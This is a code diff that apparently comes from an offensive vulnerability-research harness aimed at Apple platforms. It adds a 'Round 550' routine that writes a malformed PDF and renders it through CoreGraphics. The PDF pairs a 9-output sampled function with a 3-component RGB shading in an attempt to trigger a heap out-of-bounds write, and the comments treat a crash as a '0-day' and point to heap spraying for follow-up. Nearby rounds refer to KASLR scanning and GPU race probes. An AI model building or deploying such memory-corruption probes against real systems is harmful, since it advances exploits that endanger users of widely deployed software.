@@ -35695,6 +35695,217 @@ static void r537_shading_type7_variant(void) {
 }
 
 /* ===================================================================
+ * Round 550: ShadingType 1 (Function-based) Variant
+ *
+ * Type 1 is architecturally different from mesh types (4-7):
+ * it evaluates a 2D function at every pixel in a domain rectangle.
+ * The function MUST accept 2 inputs (x, y) and output N color components.
+ *
+ * FunctionType 2 only accepts 1 input, so we cannot reuse the mesh
+ * variant's function. Instead we use FunctionType 0 (sampled):
+ *   - 2 inputs (x, y domain)
+ *   - 9 outputs (but ColorSpace is DeviceRGB = 3 components)
+ *   - Minimal sample table (2x2 grid = 4 samples, each with 9 outputs)
+ *
+ * If CoreGraphics allocates a per-pixel color buffer sized for 3
+ * components but the function writes 9, we get a 6-double overflow
+ * per pixel evaluation — potentially a massive heap corruption.
+ * =================================================================== */
+static void r550_shading_type1_variant(void) {
+    rlog("=== Round 550: ShadingType 1 Variant (Function-based) ===\n");
+    rlog("Goal: Test if _cg_shading_type1_draw has the same OOB write\n");
+    rlog("      using FunctionType 0 (sampled) with 2 inputs, 9 outputs\n\n");
+
+    struct sigaction sa_new, sa_old_segv, sa_old_bus;
+    memset(&sa_new, 0, sizeof(sa_new));
+    sa_new.sa_sigaction = r508_sighandler;
+    sa_new.sa_flags = SA_SIGINFO;
+    sigemptyset(&sa_new.sa_mask);
+    sigaction(SIGSEGV, &sa_new, &sa_old_segv);
+    sigaction(SIGBUS, &sa_new, &sa_old_bus);
+
+    /* Build a FunctionType 0 (sampled) function:
+     *   /FunctionType 0
+     *   /Domain [0 1 0 1]        — 2 inputs: x ∈ [0,1], y ∈ [0,1]
+     *   /Range [0 1 0 1 0 1 0 1 0 1 0 1 0 1 0 1 0 1]  — 9 outputs
+     *   /Size [2 2]              — 2 samples per input dimension
+     *   /BitsPerSample 8         — 1 byte per sample value
+     *   /Length 36                — 2*2 samples * 9 outputs = 36 bytes
+     *
+     * Sample data: 4 grid points × 9 outputs each = 36 bytes.
+     * We fill with distinguishable values so overflow is identifiable. */
+
+    /* Sample table: (x0,y0), (x1,y0), (x0,y1), (x1,y1) — each 9 bytes */
+    uint8_t samples[4 * 9];
+    for (int pt = 0; pt < 4; pt++) {
+        for (int out = 0; out < 9; out++) {
+            samples[pt * 9 + out] = (uint8_t)(10 + pt * 50 + out * 5);
+        }
+    }
+    int sample_len = 36;
+
+    /* Build the PDF in memory */
+    char path[512];
+    snprintf(path, sizeof(path), "%s/Documents/shading_type1_variant.pdf",
+             getenv("HOME") ? getenv("HOME") : "/tmp");
+
+    FILE *f = fopen(path, "wb");
+    if (!f) {
+        rlog("  FAILED: cannot open %s\n", path);
+        sigaction(SIGSEGV, &sa_old_segv, NULL);
+        sigaction(SIGBUS, &sa_old_bus, NULL);
+        rlog("\n=== Round 550 complete ===\n");
+        return;
+    }
+
+    fprintf(f,
+        "%%PDF-1.7\n"
+        "1 0 obj\n"
+        "<< /Type /Catalog /Pages 2 0 R >>\n"
+        "endobj\n"
+        "\n"
+        "2 0 obj\n"
+        "<< /Type /Pages /Kids [3 0 R] /Count 1 >>\n"
+        "endobj\n"
+        "\n"
+        "3 0 obj\n"
+        "<< /Type /Page /Parent 2 0 R\n"
+        "   /MediaBox [0 0 200 200]\n"
+        "   /Contents 4 0 R\n"
+        "   /Resources << /Shading << /Sh1 5 0 R >> >> >>\n"
+        "endobj\n"
+        "\n"
+        "4 0 obj\n"
+        "<< /Length 12 >>\n"
+        "stream\n"
+        "/Sh1 sh\n"
+        "\n"
+        "endstream\n"
+        "endobj\n"
+        "\n");
+
+    /* Object 5: Type 1 shading with embedded FunctionType 0 */
+    fprintf(f,
+        "5 0 obj\n"
+        "<< /ShadingType 1\n"
+        "   /ColorSpace /DeviceRGB\n"
+        "   /Domain [0 1 0 1]\n"
+        "   /Function 6 0 R\n"
+        ">>\n"
+        "endobj\n"
+        "\n");
+
+    /* Object 6: FunctionType 0 (sampled) — 2 inputs, 9 outputs */
+    fprintf(f,
+        "6 0 obj\n"
+        "<< /FunctionType 0\n"
+        "   /Domain [0 1 0 1]\n"
+        "   /Range [0 1 0 1 0 1 0 1 0 1 0 1 0 1 0 1 0 1]\n"
+        "   /Size [2 2]\n"
+        "   /BitsPerSample 8\n"
+        "   /Length %d\n"
+        ">>\n"
+        "stream\n", sample_len);
+    fwrite(samples, 1, (size_t)sample_len, f);
+    fprintf(f, "\nendstream\nendobj\n\n");
+
+    long xref_off = ftell(f);
+    fprintf(f,
+        "xref\n"
+        "0 7\n"
+        "0000000000 65535 f \n"
+        "0000000009 00000 n \n"
+        "0000000068 00000 n \n"
+        "0000000125 00000 n \n"
+        "0000000330 00000 n \n"
+        "0000000393 00000 n \n"
+        "0000000500 00000 n \n"
+        "\n"
+        "trailer\n"
+        "<< /Size 7 /Root 1 0 R >>\n"
+        "startxref\n"
+        "%ld\n"
+        "%%%%EOF\n", xref_off);
+    fclose(f);
+
+    rlog("  PDF written: %s\n", path);
+    rlog("  FunctionType 0: 2 inputs (x,y), 9 outputs, Size=[2,2]\n");
+    rlog("  ColorSpace: DeviceRGB (3 components)\n");
+    rlog("  Mismatch: 9 outputs vs 3 components → potential 6-output OOB per pixel\n\n");
+
+    /* Render it */
+    rlog("  Rendering Type 1 shading PDF...\n");
+
+    CFURLRef url = CFURLCreateFromFileSystemRepresentation(
+        kCFAllocatorDefault, (const UInt8 *)path, (CFIndex)strlen(path), false);
+    if (!url) {
+        rlog("  FAILED: CFURLCreateFromFileSystemRepresentation\n");
+        sigaction(SIGSEGV, &sa_old_segv, NULL);
+        sigaction(SIGBUS, &sa_old_bus, NULL);
+        rlog("\n=== Round 550 complete ===\n");
+        return;
+    }
+
+    CGPDFDocumentRef doc = CGPDFDocumentCreateWithURL(url);
+    CFRelease(url);
+
+    if (!doc) {
+        rlog("  FAILED: CGPDFDocumentCreateWithURL returned NULL\n");
+        rlog("  The PDF may be malformed (check xref offsets)\n");
+        sigaction(SIGSEGV, &sa_old_segv, NULL);
+        sigaction(SIGBUS, &sa_old_bus, NULL);
+        rlog("\n=== Round 550 complete ===\n");
+        return;
+    }
+
+    CGPDFPageRef page = CGPDFDocumentGetPage(doc, 1);
+    if (!page) {
+        rlog("  FAILED: No page 1 in document\n");
+        CGPDFDocumentRelease(doc);
+        sigaction(SIGSEGV, &sa_old_segv, NULL);
+        sigaction(SIGBUS, &sa_old_bus, NULL);
+        rlog("\n=== Round 550 complete ===\n");
+        return;
+    }
+
+    CGColorSpaceRef cs = CGColorSpaceCreateDeviceRGB();
+    CGContextRef ctx = CGBitmapContextCreate(NULL, 32, 32, 8, 32 * 4,
+        cs, kCGImageAlphaPremultipliedLast);
+
+    if (ctx) {
+        rlog("  Drawing page (potential OOB write here)...\n");
+        CGContextDrawPDFPage(ctx, page);
+        rlog("  *** Render survived — no crash ***\n");
+        rlog("  If Type 1 is vulnerable, the OOB write happened silently.\n");
+        rlog("  Need heap spray + readback to confirm (like round 549).\n");
+
+        /* Check pixels for sanity */
+        uint8_t *px = (uint8_t *)CGBitmapContextGetData(ctx);
+        if (px) {
+            rlog("  Sample pixels: [0,0]=%02x%02x%02x [16,16]=%02x%02x%02x\n",
+                 px[0], px[1], px[2],
+                 px[(16 * 32 + 16) * 4], px[(16 * 32 + 16) * 4 + 1], px[(16 * 32 + 16) * 4 + 2]);
+        }
+        CGContextRelease(ctx);
+    } else {
+        rlog("  FAILED: CGBitmapContextCreate\n");
+    }
+    CGColorSpaceRelease(cs);
+    CGPDFDocumentRelease(doc);
+
+    sigaction(SIGSEGV, &sa_old_segv, NULL);
+    sigaction(SIGBUS, &sa_old_bus, NULL);
+
+    rlog("\n  Interpretation:\n");
+    rlog("  - Crash (SIGSEGV/SIGBUS): Type 1 IS vulnerable → 0-day sibling\n");
+    rlog("  - No crash + correct pixels: Function output clamped or validated\n");
+    rlog("  - No crash + black pixels: Function rejected (wrong input count?)\n");
+    rlog("  - PDF parse error: Need to fix PDF structure\n");
+    rlog("\n=== Round 550 complete ===\n");
+    fflush(stdout);
+}
+
+/* ===================================================================
  * Round 538: IOKit Property KASLR Scan
  *
  * Enumerate IOKit registry properties from accessible services and
@@ -110284,6 +110495,12 @@ new_modes:
             rlog("*** rounds=539: GPU GMMU TLBI race window probe ***\n\n");
             fflush(stdout);
             r539_gpu_gmmu_probe();
+            goto done;
+        }
+        if (rounds == 550) {
+            rlog("*** rounds=550: ShadingType 1 variant (function-based, FuncType 0) ***\n\n");
+            fflush(stdout);
+            r550_shading_type1_variant();
             goto done;
         }
         if (rounds == 538) {
